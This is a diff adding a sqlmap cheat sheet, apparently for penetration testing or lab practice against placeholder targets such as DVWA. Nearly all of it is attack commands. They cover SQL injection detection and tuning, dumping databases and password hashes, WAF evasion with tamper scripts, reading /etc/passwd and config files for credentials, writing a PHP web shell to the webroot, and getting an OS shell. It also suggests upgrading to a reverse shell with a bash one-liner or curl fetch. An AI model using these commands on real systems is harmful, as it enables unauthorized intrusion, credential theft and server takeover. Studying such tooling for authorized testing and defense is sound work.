@@ -1,0 +1,234 @@
+==================================================================
+SQLMAP ESSENTIALS -- CHEAT SHEET
+Focus: flags that matter, tuning logic, WAF bypass, OS exploitation
+==================================================================
+
+
+##################################################################
+# 1. BASIC SCANS
+##################################################################
+
+sqlmap -u 'http://target/?id=1' --batch
+# Basic GET scan. --batch answers all prompts automatically -- always include it.
+
+sqlmap -r request.txt --batch
+# Best approach: save the raw HTTP request from Burp (Ctrl+Shift+S) and point -r at it.
+# SQLMap tests every parameter in the request automatically.
+
+sqlmap -u 'http://target/login' --data='user=foo&pass=bar' --batch
+# POST data -- pass the body with --data
+
+sqlmap -u 'http://target/?id=1' --cookie='PHPSESSID=abc123' --batch
+# Authenticated scan -- pass session cookie
+
+sqlmap -u 'http://target/?id=1*' --batch
+# * marks EXACTLY where to inject -- useful when auto-detection fails
+
+sqlmap -u 'http://target/?id=1' -p id --batch
+# Test only the 'id' parameter, skip all others
+
+sqlmap -u 'http://target/?id=1' --dbms=MySQL --batch
+# Skip DBMS detection, faster -- use when you already know it's MySQL/MSSQL/etc.
+
+
+##################################################################
+# 2. VERBOSITY & DEBUGGING
+##################################################################
+
+sqlmap ... -v 3
+# Shows injected payloads -- good to see what it's actually trying
+
+sqlmap ... -v 6
+# Shows full raw HTTP requests and responses
+
+sqlmap ... --parse-errors
+# Prints DBMS error messages from responses (helps diagnose why injection fails)
+
+sqlmap ... -t /tmp/traffic.txt
+# Logs all HTTP traffic to a file for manual review
+
+sqlmap ... --proxy=http://127.0.0.1:8080
+# Route everything through Burp -- see exactly what SQLMap sends
+
+sqlmap ... --flush-session
+# Delete saved session and start fresh (fixes issues from interrupted runs)
+
+sqlmap ... --fresh-queries
+# Re-run all queries even if results are cached
+
+
+##################################################################
+# 3. TUNING -- WHEN DEFAULT SETTINGS DON'T FIND ANYTHING
+##################################################################
+
+# -- Level: how many parameters/places to test --
+sqlmap ... --level 5
+# Level 1 (default): only URL/POST params
+# Level 2: adds cookies
+# Level 3: adds User-Agent, Referer
+# Level 5: everything including HTTP headers
+
+# -- Risk: how aggressive the payloads are --
+sqlmap ... --risk 3
+# Risk 1 (default): safe payloads only
+# Risk 2: adds heavy time-based payloads
+# Risk 3: adds OR-based payloads (CAN modify data -- use carefully)
+
+# -- Technique: only try specific injection types --
+sqlmap ... --technique=BU
+# B=boolean-based, E=error-based, U=union-based, T=time-based, S=stacked, Q=inline
+# Default tries all. Narrow it down when you know what works.
+
+# -- UNION tuning --
+sqlmap ... --union-cols=12
+# Force a specific column count when auto-detection fails
+
+sqlmap ... --union-char='a'
+# Use a specific char in UNION probes instead of NULL (helps with some type checks)
+
+# -- Prefix/suffix: when query has custom wrapping --
+sqlmap ... --prefix=')' --suffix='-- -'
+# Inject ) before payload (closes bracket in original query), then comment out the rest
+# Example for query: SELECT * FROM users WHERE (id='USER_INPUT')
+sqlmap -u 'http://target/?id=1' --batch --prefix="')" --suffix="-- -"
+
+# -- Anchor on a stable string --
+sqlmap ... --string='Welcome'
+# When the page changes randomly, tell SQLMap a string that always appears on a good response
+
+
+##################################################################
+# 4. DATABASE ENUMERATION
+##################################################################
+
+sqlmap ... --dbs
+# List all databases on the server
+
+sqlmap ... -D dvwa --tables
+# List tables in a specific database
+
+sqlmap ... -D dvwa -T users --columns
+# List columns in a specific table
+
+sqlmap ... -D dvwa -T users -C user,password --dump
+# Dump specific columns -- fastest, least noise
+
+sqlmap ... -D dvwa -T users --dump
+# Dump the whole table
+
+sqlmap ... --dump-all --exclude-sysdbs
+# Dump EVERYTHING, skip system DBs (information_schema, mysql, etc.)
+
+sqlmap ... --schema
+# Dump full schema structure (all DBs + all tables + all columns) in one pass
+
+sqlmap ... --search -T user
+# Search for any table whose name contains 'user' across all DBs
+
+sqlmap ... --search -C pass
+# Search for any column whose name contains 'pass' across all DBs
+
+sqlmap ... --passwords
+# Dump and attempt to crack database user password hashes
+
+sqlmap ... --all
+# Enumerate absolutely everything (slow -- use at end, not at start)
+
+
+##################################################################
+# 5. WAF / PROTECTION BYPASS
+##################################################################
+
+# -- Random User-Agent (avoid fingerprinting) --
+sqlmap ... --random-agent
+
+# -- CSRF token handling --
+sqlmap -u URL --data='csrf=TOKEN&id=1' --csrf-token='csrf'
+# SQLMap re-fetches the token from the page automatically on every request
+
+# -- Randomise a parameter that changes (anti-replay) --
+sqlmap ... --randomize=uid
+# Generates a random value for 'uid' on every request
+
+# -- Compute a parameter value with Python --
+sqlmap ... --eval='import hashlib; h=hashlib.md5(id.encode()).hexdigest()'
+# Compute HMAC/hash for a parameter on the fly
+
+# -- Tamper scripts --
+sqlmap ... --tamper=between
+# Replaces > with BETWEEN x AND y -- evades basic comparison filters
+
+sqlmap ... --tamper=randomcase
+# Randomises keyword casing: sElEcT fRoM -- breaks case-sensitive WAF rules
+
+sqlmap ... --tamper=space2comment
+# Replaces spaces with /**/ -- breaks space-based WAF patterns
+
+sqlmap ... --tamper=modsecurityversioned
+# Wraps queries in versioned comments for ModSecurity bypass
+
+sqlmap ... --tamper=between,randomcase,space2comment
+# Stack multiple tampers with commas -- they're applied in order
+
+sqlmap --list-tampers
+# See all 50+ available tamper scripts with descriptions
+
+
+##################################################################
+# 6. OS EXPLOITATION
+##################################################################
+
+# Prerequisite: DB user needs FILE privilege (or be DBA)
+sqlmap ... --is-dba
+# Check if the current DB user has DBA (admin) privileges
+
+sqlmap ... --privileges
+# List all privileges of the current DB user
+
+# -- File read --
+sqlmap ... --file-read=/etc/passwd
+# Read a file from the server filesystem via LOAD_FILE()
+
+sqlmap ... --file-read=/var/www/html/config.php
+# Read app config (often contains DB creds)
+
+# -- File write --
+sqlmap ... --file-write=shell.php --file-dest=/var/www/html/shell.php
+# Write a local file to the server (needs FILE priv + secure_file_priv empty)
+
+# -- OS command execution --
+sqlmap ... --os-cmd=id
+# Run a single OS command
+
+sqlmap ... --os-shell
+# Interactive OS shell -- SQLMap tries INTO OUTFILE, then UDFs, then xp_cmdshell (MSSQL)
+# Pick the web language (PHP/ASP) and webroot when prompted
+
+
+##################################################################
+# QUICK DECISION GUIDE
+##################################################################
+
+Nothing detected with basic scan
+  -> --level 5 --risk 3  (test more places with more aggressive payloads)
+  -> --technique=T  (time-based blind, works even when no output is shown)
+  -> --prefix/--suffix  (if the query has custom wrapping)
+
+Getting blocked by WAF
+  -> --random-agent --tamper=between,randomcase,space2comment
+  -> Check sqlmap --list-tampers for more options
+
+Page is unstable / detection unreliable
+  -> --string='some fixed text on every good response'
+  -> --text-only  (ignore HTML tags, just compare text)
+
+Have code execution via --os-shell, want a real reverse shell
+  -> Use --os-cmd to run a bash one-liner or a curl to fetch a script
+
+MSSQL / Oracle / PostgreSQL target
+  -> --dbms=MSSQL (or Oracle, PostgreSQL) + --technique=S for stacked queries
+  -> MSSQL: --os-shell uses xp_cmdshell automatically
+
+==================================================================
+END OF CHEAT SHEET
+==================================================================
